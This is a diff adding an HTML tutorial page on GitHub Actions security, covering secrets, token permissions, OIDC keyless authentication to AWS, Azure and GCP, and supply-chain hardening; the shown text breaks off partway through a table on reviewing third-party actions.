@@ -1,0 +1,670 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>07 · Security, Secrets &amp; OIDC — GitHub Actions Zero to Hero</title>
+<link rel="stylesheet" href="assets/style.css">
+<script src="https://cdn.jsdelivr.net/npm/mermaid@10/dist/mermaid.min.js"></script>
+</head>
+<body>
+<div class="layout">
+  <aside class="sidebar" id="sidebar">
+    <div class="brand">
+      <div class="logo">GH</div>
+      <div><b>GitHub Actions</b><small>Zero → Hero Handbook</small></div>
+    </div>
+    <div class="nav-group">
+      <h4>Start Here</h4>
+      <a href="index.html"><span class="num">00</span>Home &amp; Learning Path</a>
+    </div>
+    <div class="nav-group">
+      <h4>Core Foundations</h4>
+      <a href="01-fundamentals.html"><span class="num">01</span>Fundamentals &amp; Architecture</a>
+      <a href="02-workflow-syntax.html"><span class="num">02</span>Workflow Syntax Reference</a>
+      <a href="03-events-triggers.html"><span class="num">03</span>Events &amp; Triggers</a>
+      <a href="04-expressions-contexts.html"><span class="num">04</span>Expressions &amp; Contexts</a>
+    </div>
+    <div class="nav-group">
+      <h4>Building Blocks</h4>
+      <a href="05-actions.html"><span class="num">05</span>Actions &amp; Marketplace</a>
+      <a href="06-runners-environments.html"><span class="num">06</span>Runners &amp; Environments</a>
+      <a href="07-security.html"><span class="num">07</span>Security, Secrets &amp; OIDC</a>
+      <a href="08-advanced-patterns.html"><span class="num">08</span>Advanced Patterns</a>
+    </div>
+    <div class="nav-group">
+      <h4>Apply &amp; Prove</h4>
+      <a href="09-usecases.html"><span class="num">09</span>Enterprise Pipeline Use Cases</a>
+      <a href="10-interview-qa.html"><span class="num">10</span>Technical Q&amp;A</a>
+    </div>
+  </aside>
+  <div class="backdrop" onclick="toggleNav()"></div>
+  <div class="main">
+    <div class="topbar">
+      <button onclick="toggleNav()" aria-label="Menu">☰</button>
+      <b>07 · Security, Secrets &amp; OIDC</b>
+    </div>
+    <main class="content">
+      <div class="crumbs"><a href="index.html">Home</a> › Module 07 · Security, Secrets &amp; OIDC</div>
+      <h1>07 · Security, Secrets &amp; OIDC</h1>
+      <p class="lead">Securing your pipelines — secrets, the <code>GITHUB_TOKEN</code>, least-privilege permissions, supply-chain hardening, and keyless OIDC cloud auth.</p>
+
+      <p>Continuous delivery pipelines are a high-value target: they hold credentials, they can push to production, and they execute code contributed by many people. This module walks through the controls GitHub gives you — and the discipline you must add — to run Actions safely at enterprise scale. The through-line is <b>least privilege</b>: hand each job the smallest capability set it needs, prefer short-lived tokens over stored secrets, and never trust untrusted input.</p>
+
+      <div class="grid cols-3">
+        <div class="feature"><div class="ico">🗝️</div><h3>Secrets &amp; Vars</h3><p>Encrypted, masked, scoped values injected at run time — never committed to the repo.</p></div>
+        <div class="feature"><div class="ico">🎫</div><h3>GITHUB_TOKEN</h3><p>An ephemeral, per-run token you scope down to only the API surface each job touches.</p></div>
+        <div class="feature"><div class="ico">☁️</div><h3>OIDC</h3><p>Keyless federation — the cloud trusts a short-lived GitHub-signed token instead of stored keys.</p></div>
+      </div>
+
+      <h2>1 · Secrets &amp; variables</h2>
+      <p>GitHub separates <b>secrets</b> (encrypted, masked in logs) from <b>variables</b> (plaintext configuration). Both come in three scopes. A more specific scope overrides a broader one when names collide — an environment secret shadows a repository secret of the same name.</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Scope</th><th>Secrets reference</th><th>Variables reference</th><th>Typical use</th></tr></thead>
+        <tbody>
+          <tr><td><b>Repository</b></td><td><code>${{ secrets.NPM_TOKEN }}</code></td><td><code>${{ vars.NODE_ENV }}</code></td><td>Values shared by every workflow in one repo.</td></tr>
+          <tr><td><b>Environment</b></td><td><code>${{ secrets.PROD_DB_URL }}</code></td><td><code>${{ vars.REGION }}</code></td><td>Per-stage values (prod vs staging) with protection rules &amp; approvals.</td></tr>
+          <tr><td><b>Organization</b></td><td><code>${{ secrets.ARTIFACTORY_KEY }}</code></td><td><code>${{ vars.REGISTRY_URL }}</code></td><td>Fleet-wide values, optionally limited to selected repos.</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <div class="callout note">
+        <div class="h">📏 The rules that govern secrets</div>
+        <p>Secrets are <b>encrypted at rest</b> and <b>masked in logs</b> (any exact match is replaced with <code>***</code>). They are <b>not passed to workflows triggered by a fork's <code>pull_request</code></b> by default, so malicious PRs cannot exfiltrate them. Each secret is limited to roughly <b>48&nbsp;KB</b>; store larger material (certs, keyrings) encrypted in the repo and keep only the decryption key as a secret. Secrets are <b>not automatically available to jobs</b> — you must reference them explicitly.</p>
+      </div>
+
+      <div class="code-head"><span>use-secret.yml</span><button class="copy-btn" onclick="copyCode(this)">Copy</button></div>
+<pre><code class="lang-yaml">jobs:
+  publish:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Publish package
+        env:
+          NPM_TOKEN: ${{ secrets.NPM_TOKEN }}   # injected into this step only
+          NODE_ENV: ${{ vars.NODE_ENV }}        # plaintext variable
+        run: |
+          echo "//registry.npmjs.org/:_authToken=${NPM_TOKEN}" &gt; ~/.npmrc
+          npm publish</code></pre>
+
+      <div class="callout tip">
+        <div class="h">💡 Prefer <code>env:</code> over inline interpolation</div>
+        <p>Map a secret into an <code>env:</code> variable and read it as <code>$NPM_TOKEN</code> in the shell, rather than embedding <code>${{ secrets.X }}</code> directly in the <code>run:</code> string. This keeps the value out of the command line, avoids quoting/injection surprises, and scopes it to a single step.</p>
+      </div>
+
+      <h3>1.1 · Precedence when names collide</h3>
+      <p>When the same name exists at more than one scope, GitHub resolves it <b>most-specific-wins</b>. This lets a team define a safe org default and override it for one repo or one stage without renaming anything.</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>If a name is defined at…</th><th>…the effective value comes from</th><th>Losing scopes</th></tr></thead>
+        <tbody>
+          <tr><td>Organization only</td><td><span class="pill">Organization</span></td><td>—</td></tr>
+          <tr><td>Organization + Repository</td><td><span class="pill">Repository</span></td><td>Organization</td></tr>
+          <tr><td>Organization + Repository + Environment</td><td><span class="pill g">Environment</span></td><td>Repository, Organization</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <div class="callout note">
+        <div class="h">🧭 Secrets vs. variables — pick the right store</div>
+        <p>Use a <b>secret</b> for anything whose disclosure is harmful: tokens, passwords, private keys, connection strings. Use a <b>variable</b> (<code>vars.*</code>) for non-sensitive config that you <i>want</i> readable in logs: region names, feature flags, image tags, public client IDs. Variables are <b>not masked</b> — never store credentials in them. Only secrets survive being referenced in a fork PR (they are withheld); variables from the base repo are still exposed, so treat them as public.</p>
+      </div>
+
+      <h3>1.2 · What masking does — and does not — catch</h3>
+      <p>The runner replaces any <b>exact substring match</b> of a registered secret with <code>***</code>. Masking is literal and un-clever: transform the value even slightly and it prints in the clear. Register derived values at run time with the <code>add-mask</code> workflow command.</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Situation</th><th>Masked?</th><th>Why</th></tr></thead>
+        <tbody>
+          <tr><td>Secret printed verbatim</td><td><span class="pill g">Yes</span></td><td>Exact string match against the registered value.</td></tr>
+          <tr><td>Secret <code>base64</code>-encoded before logging</td><td><span class="pill r">No</span></td><td>The encoded bytes differ from the registered string.</td></tr>
+          <tr><td>Secret embedded inside a JSON blob, logged field-by-field</td><td><span class="pill w">Partly</span></td><td>Only the exact field value matches; surrounding structure does not.</td></tr>
+          <tr><td>A token you built at run time (e.g. concatenated)</td><td><span class="pill r">No</span></td><td>Never registered — call <code>::add-mask::</code> to redact it.</td></tr>
+          <tr><td>Multi-line secret (PEM key)</td><td><span class="pill w">Line-by-line</span></td><td>Each line is masked separately; reformatting can leak.</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <div class="code-head"><span>add-mask.yml</span><button class="copy-btn" onclick="copyCode(this)">Copy</button></div>
+<pre><code class="lang-yaml">- name: Derive and protect a value
+  env:
+    ROOT_SECRET: ${{ secrets.ROOT_SECRET }}
+  run: |
+    DERIVED=$(printf '%s' "$ROOT_SECRET" | sha256sum | cut -d' ' -f1)
+    echo "::add-mask::$DERIVED"     # redact it from every later log line
+    echo "computed=$DERIVED" &gt;&gt; "$GITHUB_OUTPUT"</code></pre>
+
+      <div class="callout warn">
+        <div class="h">⚠️ Short and structural secrets weaken masking</div>
+        <p>Very short secrets (a few characters) or values that also appear as ordinary words can cause noisy or unreliable redaction. Prefer long, high-entropy secrets, and never rely on masking as a security boundary — it is a safety net for accidents, <b>not</b> a control that stops a determined exfiltration.</p>
+      </div>
+
+      <h2>2 · The <code>GITHUB_TOKEN</code></h2>
+      <p>Every workflow run receives an automatically-generated installation access token exposed as <span class="objref">secrets.GITHUB_TOKEN</span> and as <code>${{ github.token }}</code>. You do not create it and you cannot see it — GitHub mints it when the job starts and <b>revokes it the moment the job finishes</b> (maximum lifetime 24 hours). It authenticates to <i>this</i> repository's Git and REST/GraphQL API, so most actions that call the API (<code>gh</code> CLI, <code>actions/checkout</code>, release publishers) use it transparently.</p>
+
+      <div class="grid cols-2">
+        <div class="card"><h3>What it can do</h3><p>Clone/push to the repo, comment on PRs and issues, create checks and releases, publish to GitHub Packages — all scoped to the single repository the run belongs to.</p></div>
+        <div class="card"><h3>Why restrict it</h3><p>A compromised step or malicious dependency runs <i>with this token</i>. If it has write access to <code>contents</code>, it can push code. Default to read-only and grant up only what a job proves it needs.</p></div>
+      </div>
+
+      <div class="callout warn">
+        <div class="h">⚠️ Tokens do not trigger further workflows</div>
+        <p>Events created using <code>GITHUB_TOKEN</code> (e.g. pushing a commit or opening a PR) will <b>not</b> trigger another workflow run — this prevents accidental recursion. If you deliberately need a downstream workflow to fire, use a GitHub App token or a PAT instead.</p>
+      </div>
+
+      <h3>2.1 · The organization/repo default — set it to read-only</h3>
+      <p>Before any <code>permissions:</code> block is evaluated, the token starts from an <b>account-wide default</b> configured under <span class="objref">Settings → Actions → General → Workflow permissions</span>. Two options exist, and the choice sets the floor for every workflow that does not declare its own block.</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Default setting</th><th>Token starts as</th><th>Recommendation</th></tr></thead>
+        <tbody>
+          <tr><td><b>Read and write permissions</b> (legacy default)</td><td>Write on nearly all scopes</td><td><span class="pill r">Avoid</span> — over-broad; one compromised step can push code.</td></tr>
+          <tr><td><b>Read repository contents and packages permissions</b></td><td>Read-only baseline</td><td><span class="pill g">Preferred</span> — forces workflows to opt into write explicitly.</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <div class="callout tip">
+        <div class="h">💡 Two independent toggles</div>
+        <p>The same settings page has a separate switch: <b>“Allow GitHub Actions to create and approve pull requests.”</b> Leave it <b>off</b> unless a workflow genuinely needs it — it is a common privilege-escalation vector because a bot approving its own PR can defeat required-review protections. Enterprise and org admins can enforce the read-only default across all repos so individual teams cannot regress it.</p>
+      </div>
+
+      <h3>2.2 · What the token looks like in a fork PR</h3>
+      <p>When a workflow runs from a <b>forked</b> repository via <code>pull_request</code>, GitHub deliberately weakens the token: it becomes <b>read-only regardless of your <code>permissions:</code> block</b>, and <b>no secrets are provided</b>. This is why fork CI cannot push, comment with elevated rights, or read your production credentials — and why you must never use <code>pull_request_target</code> to “fix” that without extreme care (see §11).</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Trigger</th><th>Token max scope</th><th>Secrets available?</th></tr></thead>
+        <tbody>
+          <tr><td><code>push</code> / same-repo <code>pull_request</code></td><td>As declared in <code>permissions:</code></td><td><span class="pill g">Yes</span></td></tr>
+          <tr><td><code>pull_request</code> from a <b>fork</b></td><td>Forced read-only</td><td><span class="pill r">No</span></td></tr>
+          <tr><td><code>pull_request_target</code></td><td>As declared (runs in base-repo context)</td><td><span class="pill w">Yes — dangerous</span></td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <h2>3 · <code>permissions</code> — least privilege</h2>
+      <p>The <code>permissions</code> key controls exactly what <code>GITHUB_TOKEN</code> can do. It is the single most important hardening control in Actions. Set it at the <b>workflow level</b> as a baseline and override per <b>job</b> where a job needs more. Any scope you do not list defaults to <code>none</code> once you declare a <code>permissions</code> block.</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Scope</th><th>Grants (write)</th><th>Values</th></tr></thead>
+        <tbody>
+          <tr><td><code>contents</code></td><td>Push commits, tags, releases; read code</td><td><span class="pill g">read</span> <span class="pill w">write</span> <span class="pill r">none</span></td></tr>
+          <tr><td><code>pull-requests</code></td><td>Create/label/comment on PRs</td><td>read · write · none</td></tr>
+          <tr><td><code>issues</code></td><td>Create/comment/label issues</td><td>read · write · none</td></tr>
+          <tr><td><code>packages</code></td><td>Publish to GitHub Packages</td><td>read · write · none</td></tr>
+          <tr><td><code>deployments</code></td><td>Create deployment statuses</td><td>read · write · none</td></tr>
+          <tr><td><code>checks</code></td><td>Create check runs/annotations</td><td>read · write · none</td></tr>
+          <tr><td><code>actions</code></td><td>Manage workflow runs/artifacts</td><td>read · write · none</td></tr>
+          <tr><td><code>statuses</code></td><td>Set commit statuses</td><td>read · write · none</td></tr>
+          <tr><td><code>security-events</code></td><td>Upload SARIF / code scanning</td><td>read · write · none</td></tr>
+          <tr><td><code>id-token</code></td><td><b>Request an OIDC token</b> (keyless cloud auth)</td><td><span class="pill w">write</span> · none</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <div class="code-head"><span>least-privilege.yml</span><button class="copy-btn" onclick="copyCode(this)">Copy</button></div>
+<pre><code class="lang-yaml">name: CI
+permissions: {}          # deny everything by default at workflow level
+
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read      # only what checkout needs
+    steps:
+      - uses: actions/checkout@v4
+      - run: npm ci &amp;&amp; npm test
+
+  release:
+    needs: test
+    runs-on: ubuntu-latest
+    permissions:
+      contents: write     # this job alone may push tags/releases
+    steps:
+      - uses: actions/checkout@v4
+      - run: npx semantic-release
+        env:
+          GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}</code></pre>
+
+      <div class="callout danger">
+        <div class="h">🛑 Start from zero, grant up</div>
+        <p>Set <span class="objref">permissions: {}</span> (or <span class="objref">permissions: read-all</span> as a milder baseline) at the top of every workflow, then add the minimum scopes each job needs. Never rely on the account/org default — it may be the legacy <b>read/write-all</b>. Remember: <b><code>id-token: write</code> is required for OIDC</b> and must be granted explicitly on any job that requests a cloud token.</p>
+      </div>
+
+      <h3>3.1 · Full permissions-scopes reference</h3>
+      <p>Every scope accepts <code>read</code>, <code>write</code>, or <code>none</code>. Two shorthands set them all at once: <code>read-all</code> and <code>write-all</code>. The complete list of scopes the <code>GITHUB_TOKEN</code> understands:</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Scope</th><th><code>read</code> allows</th><th><code>write</code> additionally allows</th><th>Common need</th></tr></thead>
+        <tbody>
+          <tr><td><code>actions</code></td><td>List/download workflow runs, artifacts, logs</td><td>Cancel/re-run workflows, delete artifacts</td><td>Reusable ops workflows, artifact cleanup</td></tr>
+          <tr><td><code>attestations</code></td><td>Read artifact attestations</td><td>Create build provenance/SLSA attestations</td><td>Supply-chain signing (<code>attest-build-provenance</code>)</td></tr>
+          <tr><td><code>checks</code></td><td>Read check runs &amp; suites</td><td>Create/update check runs and annotations</td><td>Test reporters, custom status UIs</td></tr>
+          <tr><td><code>contents</code></td><td>Clone/read code, releases, tags</td><td>Push commits/tags, create releases, edit wiki</td><td>Checkout (<code>read</code>), release/tag automation (<code>write</code>)</td></tr>
+          <tr><td><code>deployments</code></td><td>Read deployments &amp; statuses</td><td>Create deployments and deployment statuses</td><td>Environment/deploy tracking</td></tr>
+          <tr><td><code>discussions</code></td><td>Read Discussions</td><td>Create/edit/close discussions &amp; comments</td><td>Community automation</td></tr>
+          <tr><td><code>id-token</code></td><td>—</td><td>Request a signed OIDC JWT (<code>write</code> only)</td><td>Keyless cloud auth (AWS/Azure/GCP)</td></tr>
+          <tr><td><code>issues</code></td><td>Read issues &amp; milestones</td><td>Create/comment/label/assign/close issues</td><td>Triage bots, stale-issue automation</td></tr>
+          <tr><td><code>models</code></td><td>Access GitHub Models inference (<code>read</code>)</td><td>—</td><td>AI-in-workflow prototypes</td></tr>
+          <tr><td><code>packages</code></td><td>Pull from GitHub Packages / GHCR</td><td>Publish/overwrite packages &amp; images</td><td>Container/image publishing</td></tr>
+          <tr><td><code>pages</code></td><td>Read Pages builds</td><td>Request/deploy a Pages build</td><td>GitHub Pages deploys</td></tr>
+          <tr><td><code>pull-requests</code></td><td>Read PRs &amp; review comments</td><td>Open/label/comment/merge/close PRs</td><td>Release-please, PR labelers</td></tr>
+          <tr><td><code>repository-projects</code></td><td>Read Projects (classic)</td><td>Add/move cards, manage columns</td><td>Board automation</td></tr>
+          <tr><td><code>security-events</code></td><td>Read code-scanning &amp; Dependabot alerts</td><td>Upload SARIF, dismiss alerts</td><td>CodeQL / third-party scanners</td></tr>
+          <tr><td><code>statuses</code></td><td>Read commit statuses</td><td>Set commit status (success/failure/pending)</td><td>External CI mirrors, gate signals</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <div class="callout note">
+        <div class="h">📝 Scope semantics to remember</div>
+        <p><b><code>none</code></b> removes a scope entirely — the token can neither read nor write it. Declaring <i>any</i> <code>permissions:</code> block resets every unlisted scope to <code>none</code>, so an explicit block is effectively an allow-list. <code>id-token</code> is special: it has no meaningful <code>read</code> level — you either grant <code>write</code> (to request a token) or leave it absent. GitHub adds new scopes over time (<code>attestations</code>, <code>models</code> are recent), so a <code>permissions: {}</code> baseline future-proofs you against silently inheriting a new capability.</p>
+      </div>
+
+      <h2>4 · OIDC — keyless cloud authentication</h2>
+      <p>Storing long-lived cloud credentials (an AWS access key, an Azure client secret) as GitHub secrets is a liability: they rarely rotate, they live in many places, and a leak grants standing access. <b>OpenID Connect (OIDC)</b> removes them entirely. At run time the workflow asks GitHub for a short-lived, cryptographically signed <b>JWT</b> describing the run (its repo, branch, environment, and more). The cloud provider is configured to <i>trust GitHub as an identity provider</i> and to exchange that token for temporary credentials — but only if the token's claims match a policy you defined.</p>
+
+      <div class="diagram">
+        <div class="mermaid">
+sequenceDiagram
+    participant W as Workflow job
+    participant G as GitHub OIDC provider
+    participant C as Cloud (AWS/Azure/GCP)
+    W-&gt;&gt;G: Request OIDC token (needs id-token: write)
+    G--&gt;&gt;W: Signed JWT with claims (repo, ref, environment, sub)
+    W-&gt;&gt;C: Present JWT to assume role / login
+    C-&gt;&gt;C: Validate signature &amp; trust policy (issuer + sub claim)
+    C--&gt;&gt;W: Short-lived credentials (minutes)
+    W-&gt;&gt;C: Call cloud APIs with temporary creds
+        </div>
+        <div class="cap">Figure 7.1 — Keyless federation: no long-lived cloud secret ever leaves the cloud account.</div>
+      </div>
+
+      <div class="callout tip">
+        <div class="h">💡 What the cloud checks</div>
+        <p>The federated trust matches claims such as the <b>issuer</b> (<code>https://token.actions.githubusercontent.com</code>) and the <b>subject</b> (<code>sub</code>), e.g. <code>repo:acme/api:ref:refs/heads/main</code> or <code>repo:acme/api:environment:production</code>. Scope trust tightly to a branch or environment so a fork or feature branch cannot assume your production role.</p>
+      </div>
+
+      <h3>4.1 · The <code>sub</code> claim — every format</h3>
+      <p>The <code>sub</code> (subject) claim is the string your cloud trust policy pins on. Its shape depends on <i>what triggered the run</i>. Match it exactly; a trailing wildcard (<code>StringLike</code>) is convenient but loosens trust, so prefer <code>StringEquals</code> where you can.</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Run context</th><th><code>sub</code> value</th></tr></thead>
+        <tbody>
+          <tr><td>Push / PR on a branch</td><td><code>repo:OWNER/REPO:ref:refs/heads/BRANCH</code></td></tr>
+          <tr><td>Tag build</td><td><code>repo:OWNER/REPO:ref:refs/tags/TAG</code></td></tr>
+          <tr><td>Job bound to an environment</td><td><code>repo:OWNER/REPO:environment:ENV_NAME</code></td></tr>
+          <tr><td>Pull request event</td><td><code>repo:OWNER/REPO:pull_request</code></td></tr>
+          <tr><td>Any ref (broad — avoid)</td><td><code>repo:OWNER/REPO:*</code></td></tr>
+          <tr><td>Reusable workflow (called)</td><td><code>repo:OWNER/REPO:ref:...</code> + <code>job_workflow_ref</code> claim</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <div class="callout tip">
+        <div class="h">💡 Beyond <code>sub</code> — the full claim set &amp; customization</div>
+        <p>The JWT carries many claims you can condition on: <code>repository</code>, <code>repository_owner</code>, <code>ref</code>, <code>ref_type</code>, <code>environment</code>, <code>actor</code>, <code>workflow</code>, <code>job_workflow_ref</code>, <code>runner_environment</code>, and <code>run_id</code>. You can also <b>customize the <code>sub</code> format</b> per repository via the REST API (<code>PUT /repos/{owner}/{repo}/actions/oidc/customization/sub</code>) — for example include <code>context</code> so the subject becomes <code>repo:acme/api:environment:production</code> even on push, letting one role trust one environment precisely. Prefer conditioning on <code>environment</code> for production so approvals gate cloud access.</p>
+      </div>
+
+      <div class="callout warn">
+        <div class="h">⚠️ Always pin <code>repository_owner</code> or full repo</div>
+        <p>A trust policy that matches only <code>ref:refs/heads/main</code> without binding the <b>owner/repo</b> can be satisfied by <i>any</i> GitHub repository with a <code>main</code> branch. Always include the full <code>repo:OWNER/REPO</code> prefix (or an explicit <code>repository_owner</code> condition) so only <i>your</i> repositories can federate in.</p>
+      </div>
+
+      <h2>5 · OIDC with AWS</h2>
+      <p>No <code>aws_access_key_id</code> / <code>aws_secret_access_key</code> secrets are stored. The job requests a token and <code>configure-aws-credentials</code> exchanges it via STS <code>AssumeRoleWithWebIdentity</code>.</p>
+
+      <div class="code-head"><span>oidc-aws.yml</span><button class="copy-btn" onclick="copyCode(this)">Copy</button></div>
+<pre><code class="lang-yaml">name: Deploy to AWS
+on:
+  push:
+    branches: [main]
+
+permissions:
+  id-token: write      # REQUIRED to request the OIDC token
+  contents: read       # for checkout
+
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Configure AWS credentials (keyless)
+        uses: aws-actions/configure-aws-credentials@v4
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/github-actions-deploy
+          aws-region: us-east-1
+      - name: Deploy
+        run: aws s3 sync ./dist s3://my-app-bucket --delete</code></pre>
+
+      <div class="callout note">
+        <div class="h">🔐 The IAM side</div>
+        <p>The IAM role's <b>trust policy</b> lists the GitHub OIDC provider (<code>token.actions.githubusercontent.com</code>) as a federated principal and conditions on the <code>sub</code> claim, e.g. <code>"token.actions.githubusercontent.com:sub": "repo:acme/api:ref:refs/heads/main"</code>. Only runs matching that subject can assume the role.</p>
+      </div>
+
+      <div class="code-head"><span>aws-iam-trust-policy.json</span><button class="copy-btn" onclick="copyCode(this)">Copy</button></div>
+<pre><code class="lang-json">{
+  "Version": "2012-10-17",
+  "Statement": [{
+    "Effect": "Allow",
+    "Principal": {
+      "Federated": "arn:aws:iam::123456789012:oidc-provider/token.actions.githubusercontent.com"
+    },
+    "Action": "sts:AssumeRoleWithWebIdentity",
+    "Condition": {
+      "StringEquals": {
+        "token.actions.githubusercontent.com:aud": "sts.amazonaws.com",
+        "token.actions.githubusercontent.com:sub": "repo:acme/api:environment:production"
+      }
+    }
+  }]
+}</code></pre>
+
+      <div class="callout danger">
+        <div class="h">🛑 <code>StringLike</code> wildcards are a footgun</div>
+        <p>A condition like <code>"...:sub": "repo:acme/api:*"</code> lets <b>every branch, tag, and PR</b> in the repo assume the role — including an attacker's feature branch. Use <code>StringEquals</code> pinned to a specific branch or environment. Also always assert the <code>aud</code> (audience) claim (<code>sts.amazonaws.com</code>); omitting it is a known misconfiguration that broadens who can exchange a token.</p>
+      </div>
+
+      <h2>6 · OIDC with Azure</h2>
+      <p>Azure uses a <b>federated credential</b> on an app registration / managed identity. <code>azure/login</code> logs in with the client, tenant, and subscription IDs — <b>no client secret</b>.</p>
+
+      <div class="code-head"><span>oidc-azure.yml</span><button class="copy-btn" onclick="copyCode(this)">Copy</button></div>
+<pre><code class="lang-yaml">permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Azure login (OIDC, no secret)
+        uses: azure/login@v2
+        with:
+          client-id: ${{ vars.AZURE_CLIENT_ID }}
+          tenant-id: ${{ vars.AZURE_TENANT_ID }}
+          subscription-id: ${{ vars.AZURE_SUBSCRIPTION_ID }}
+      - name: Deploy web app
+        run: az webapp up --name my-app --resource-group prod-rg</code></pre>
+
+      <div class="callout note">
+        <div class="h">🔐 The Azure side</div>
+        <p>On the app registration (or user-assigned managed identity) you add a <b>federated identity credential</b> with issuer <code>https://token.actions.githubusercontent.com</code>, an <b>audience</b> of <code>api://AzureADTokenExchange</code>, and a <b>subject</b> matching the run (<code>repo:acme/api:environment:production</code>). No client secret is created, so there is nothing to rotate or leak. Grant the identity only the RBAC role it needs on the target resource group — least privilege applies to the cloud side too.</p>
+      </div>
+
+      <h2>6.5 · OIDC with Google Cloud</h2>
+      <p>GCP uses <b>Workload Identity Federation</b>: a <i>workload identity pool</i> holds a <i>provider</i> that trusts GitHub's issuer, and an attribute mapping ties the token's claims to a Google service account the run may impersonate. The <code>google-github-actions/auth</code> action performs the exchange — again, <b>no service-account JSON key</b> is stored.</p>
+
+      <div class="code-head"><span>oidc-gcp.yml</span><button class="copy-btn" onclick="copyCode(this)">Copy</button></div>
+<pre><code class="lang-yaml">permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Authenticate to Google Cloud (keyless)
+        uses: google-github-actions/auth@v2
+        with:
+          workload_identity_provider: projects/123456789/locations/global/workloadIdentityPools/github-pool/providers/github-provider
+          service_account: deployer@my-project.iam.gserviceaccount.com
+      - name: Deploy to Cloud Run
+        run: gcloud run deploy my-app --image gcr.io/my-project/my-app --region us-central1</code></pre>
+
+      <div class="callout warn">
+        <div class="h">⚠️ Add an attribute condition on the pool provider</div>
+        <p>When you create the provider, map <code>attribute.repository=assertion.repository</code> and add a <b>condition</b> such as <code>assertion.repository_owner == 'acme'</code>. Without a condition, <i>any</i> GitHub repository can obtain a token accepted by the pool; the IAM binding on the service account (<code>principalSet://…/attribute.repository/acme/api</code>) is what finally restricts impersonation to your repo. Configure both layers.</p>
+      </div>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Provider</th><th>Login action</th><th>Trust anchor object</th><th>What replaces the stored key</th></tr></thead>
+        <tbody>
+          <tr><td><b>AWS</b></td><td><code>aws-actions/configure-aws-credentials</code></td><td>IAM OIDC provider + role trust policy</td><td><code>AssumeRoleWithWebIdentity</code> → STS temp creds</td></tr>
+          <tr><td><b>Azure</b></td><td><code>azure/login</code></td><td>Federated identity credential on an app/MI</td><td>OIDC token exchange → AAD access token</td></tr>
+          <tr><td><b>GCP</b></td><td><code>google-github-actions/auth</code></td><td>Workload Identity Pool + provider</td><td>SA impersonation → short-lived access token</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <h2>7 · Supply-chain hardening checklist</h2>
+      <p>The actions and dependencies your workflow pulls in run with your token and your secrets. Treat them as part of your attack surface.</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Control</th><th>Why it matters</th></tr></thead>
+        <tbody>
+          <tr><td><b>Pin actions to a full commit SHA</b></td><td>Tags (<code>@v4</code>) are mutable — an attacker who moves a tag ships you new code. <code>uses: actions/checkout@8ade135...</code> is immutable.</td></tr>
+          <tr><td><b>Set minimal <code>permissions</code></b></td><td>Caps the blast radius of any compromised step to the scopes you granted.</td></tr>
+          <tr><td><b>Restrict allowed actions (org policy)</b></td><td>Allow-list verified/first-party actions so nobody can introduce an arbitrary Marketplace action.</td></tr>
+          <tr><td><b>Environment protection for prod</b></td><td>Required reviewers, wait timers, and branch limits gate who and what can deploy.</td></tr>
+          <tr><td><b>Avoid <code>pull_request_target</code> + checkout of PR head</b></td><td>That combination runs untrusted fork code <i>with</i> repo secrets — a classic exfiltration path.</td></tr>
+          <tr><td><b>Never echo secrets</b></td><td>Prevents accidental logging and masking bypass.</td></tr>
+          <tr><td><b>CODEOWNERS on <code>.github/workflows/</code></b></td><td>Forces review of any change to CI itself.</td></tr>
+          <tr><td><b>Dependabot for actions</b></td><td>Keeps pinned SHAs current with security fixes automatically.</td></tr>
+          <tr><td><b>OIDC over static keys</b></td><td>Removes standing cloud credentials entirely.</td></tr>
+        </tbody>
+      </table>
+      </div>
+
+      <h3>7.1 · A hardening runbook</h3>
+      <p>Apply these in order when locking down a repository's CI. Each step reduces blast radius independently, so partial adoption still helps.</p>
+
+      <ol class="steps">
+        <li>Set the org/repo default token to <b>read-only</b> and disable “Actions can create &amp; approve PRs.”</li>
+        <li>Add <code>permissions: {}</code> at the top of every workflow; grant scopes per job.</li>
+        <li>Pin every third-party <code>uses:</code> to a <b>full commit SHA</b> and enable Dependabot for <code>github-actions</code>.</li>
+        <li>Restrict allowed actions org-wide to first-party + a vetted allow-list.</li>
+        <li>Protect <code>.github/workflows/**</code> with <code>CODEOWNERS</code> and require review.</li>
+        <li>Enforce branch protection with required status checks and required reviews on default/release branches.</li>
+        <li>Gate production behind a protected <b>environment</b> (reviewers, wait timer, allowed branches).</li>
+        <li>Replace long-lived cloud keys with <b>OIDC</b>; enable secret scanning + push protection.</li>
+      </ol>
+
+      <h3>7.2 · Reviewing a third-party action</h3>
+      <p>A Marketplace action is arbitrary code that runs with your token and (potentially) your secrets. Before you add one, review it like a dependency you are vendoring.</p>
+
+      <div class="table-wrap">
+      <table>
+        <thead><tr><th>Check</th><th>What to look for</th></tr></thead>
+        <tbody>
